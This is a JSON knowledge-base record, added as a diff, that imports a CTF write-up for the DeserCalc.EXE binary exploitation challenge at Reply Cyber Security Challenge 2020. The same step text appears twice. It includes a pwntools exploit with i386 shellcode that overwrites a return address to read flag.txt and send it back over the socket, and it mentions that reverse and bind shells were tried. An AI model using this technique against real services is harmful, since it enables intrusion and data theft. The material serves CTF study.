@@ -1,0 +1,182 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "challenge",
+  "search_visibility": "evidence",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "challenge",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {
+    "event": "Reply Cyber Security Challenge 2020",
+    "task": "DeserCalc.EXE",
+    "tags": [
+      "pwn",
+      "shellcode"
+    ],
+    "team": "NotSoStraight",
+    "original_url": ""
+  },
+  "quality_flags": [
+    "ctftime_import",
+    "untrusted_external_content",
+    "full_text",
+    "enriched_late"
+  ],
+  "id": "ctftime-2020-24123",
+  "technique_id": "TECH-9E8976B5840C6638",
+  "name": "DeserCalc.EXE — Reply Cyber Security Challenge 2020",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "general",
+  "platform": "",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "DeserCalc.EXE We have the binary of the server and the binary of the client. The server can compute operations in Reverse Polish Notation. It's easy to crash the server sending lots of data to cause an overflow. Using gdb we can see that the program tried to execute an instruction on a specific address that we can control, however the address of the instruction is specified on the heap, so it's not easy to create a rop chain to execute arbitrary functions. What we did was to set as return addres",
+  "concept": "Metadata Only CTFtime entry for DeserCalc.EXE at Reply Cyber Security Challenge 2020; tags: pwn, shellcode.",
+  "objective": "Metadata Only CTFtime entry for DeserCalc.EXE at Reply Cyber Security Challenge 2020; tags: pwn, shellcode.",
+  "prerequisites": [],
+  "indicators": [
+    "pwn",
+    "shellcode"
+  ],
+  "flag_method": {
+    "location": "Writeup",
+    "format": "event-specific"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ctftime/2020",
+    "url": "https://ctftime.org/writeup/24123",
+    "author": "NotSoStraight",
+    "license": "respective authors",
+    "path": "writeup/24123",
+    "retrieved_at": "2026-11-29T00:00:00+00:00",
+    "content_sha256": "a43f8927302af29e839dd0a961e659ba7eb5e5589861c9d2930ebe6817c99f5a",
+    "usage_note": "Imported from CTFtime for local study; original writeup remains under its author terms.",
+    "source_urls": [
+      "https://ctftime.org/writeup/24123",
+      "http://gamebox1.reply.it"
+    ]
+  },
+  "source_urls": [
+    "https://ctftime.org/writeup/24123",
+    "http://gamebox1.reply.it"
+  ],
+  "source_repository": "ctftime/2020",
+  "author": "NotSoStraight",
+  "license": "respective authors",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Imported from CTFtime; not independently executed.",
+    "evidence": "",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-11-29T00:00:00+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Imported from CTFtime; tags are author-supplied and the writeup was not independently reproduced. Late enrichment fetched the CTFtime page; not independently executed.",
+  "when": {
+    "signals": [
+      "DeserCalc.EXE",
+      "Reply Cyber Security Challenge 2020",
+      "pwn",
+      "shellcode"
+    ],
+    "services": [],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "DeserCalc.EXE",
+      "action": "We have the binary of the server and the binary of the client. The server can compute operations in Reverse Polish Notation. It's easy to crash the server sending lots of data to cause an overflow. Using gdb we can see that the program tried to execute an instruction on a specific address that we can control, however the address of the instruction is specified on the heap, so it's not easy to create a rop chain to execute arbitrary functions. What we did was to set as return address the address of a rop gadget `pop ebp; ret`, because we see that in the stack there was our input (aaaaaaaa):\n\n``` 00:0000│ esp 0xffffd9fc —▸ 0x8049a4d ◂— add esp, 0x10 # this parameter will be popped away with pop ebp; 01:0004│ 0xffffda00 —▸ 0xffffda10 ◂— 0x616161616161 # our input -> executed with ret; ```\n\nSince the server's binary has the stack executable we can override the \"aaaaaaaa\" -> 0x61616161616161 with a shellcode, We tried with a bind shell or reverse shell shellcode but the firewall blocked our connections. So we crafted our shellcode that:\n\n1. open the file `flag.txt` 2. read the content of flag.txt and write the content inside a chunk in the heap -> there was already a function in the binary to do this and the chunk in the heap is always the same since PIE is disabled. 3. send back to us the content of the chunk in the heap using the socket file descriptor (4) -> there was already a function in the binary to do this\n\nexploit:\n\n```py #!/usr/bin/env python3\n\nfrom pwn import * import string\n\ncontext.log_level = \"debug\" context.arch = \"i386\"\n\nPADDING = 204 PASSWORD = b\"JustPwnThis!\"\n\npop_ebp_ret = p32(0x0804AD23) flag = b\"./flag.txt\\x00\\x00\"[::-1] shellcode = asm( f\"\"\" xor ecx, ecx mul ecx mov al, 0x05 push ecx push <REDACTED_FLAG> push <REDACTED_FLAG> push <REDACTED_FLAG> mov ebx, esp int 0x80 push {hex(0x804a8c8+9712)} mov edx, esp push 0x100 push edx push eax mov edx, 0x804a5ca call edx pop eax pop ebx push ebx push 4 mov edx, 0x0804a650 call edx \"\"\" ).ljust(PADDING, b\"\\x90\")\n\npayload = p32(0x804A8C8) + shellcode + pop_ebp_ret",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "step-1",
+      "order": 1,
+      "phase": "analysis",
+      "title": "DeserCalc.EXE",
+      "action": "We have the binary of the server and the binary of the client. The server can compute operations in Reverse Polish Notation. It's easy to crash the server sending lots of data to cause an overflow. Using gdb we can see that the program tried to execute an instruction on a specific address that we can control, however the address of the instruction is specified on the heap, so it's not easy to create a rop chain to execute arbitrary functions. What we did was to set as return address the address of a rop gadget `pop ebp; ret`, because we see that in the stack there was our input (aaaaaaaa):\n\n``` 00:0000│ esp 0xffffd9fc —▸ 0x8049a4d ◂— add esp, 0x10 # this parameter will be popped away with pop ebp; 01:0004│ 0xffffda00 —▸ 0xffffda10 ◂— 0x616161616161 # our input -> executed with ret; ```\n\nSince the server's binary has the stack executable we can override the \"aaaaaaaa\" -> 0x61616161616161 with a shellcode, We tried with a bind shell or reverse shell shellcode but the firewall blocked our connections. So we crafted our shellcode that:\n\n1. open the file `flag.txt` 2. read the content of flag.txt and write the content inside a chunk in the heap -> there was already a function in the binary to do this and the chunk in the heap is always the same since PIE is disabled. 3. send back to us the content of the chunk in the heap using the socket file descriptor (4) -> there was already a function in the binary to do this\n\nexploit:\n\n```py #!/usr/bin/env python3\n\nfrom pwn import * import string\n\ncontext.log_level = \"debug\" context.arch = \"i386\"\n\nPADDING = 204 PASSWORD = b\"JustPwnThis!\"\n\npop_ebp_ret = p32(0x0804AD23) flag = b\"./flag.txt\\x00\\x00\"[::-1] shellcode = asm( f\"\"\" xor ecx, ecx mul ecx mov al, 0x05 push ecx push <REDACTED_FLAG> push <REDACTED_FLAG> push <REDACTED_FLAG> mov ebx, esp int 0x80 push {hex(0x804a8c8+9712)} mov edx, esp push 0x100 push edx push eax mov edx, 0x804a5ca call edx pop eax pop ebx push ebx push 4 mov edx, 0x0804a650 call edx \"\"\" ).ljust(PADDING, b\"\\x90\")\n\npayload = p32(0x804A8C8) + shellcode + pop_ebp_ret",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "source_import",
+      "source_url": "https://ctftime.org/writeup/24123",
+      "name": "DeserCalc.EXE",
+      "validation_status": "imported",
+      "action": "review_source_import",
+      "at": "2026-11-29T00:00:00+00:00",
+      "note": "CTFtime 2020 writeup imported; tags and content need review before promotion."
+    }
+  ],
+  "created_at": "2026-11-30T01:56:45.459913+00:00",
+  "updated_at": "2026-11-30T02:51:10.268168+00:00"
+}
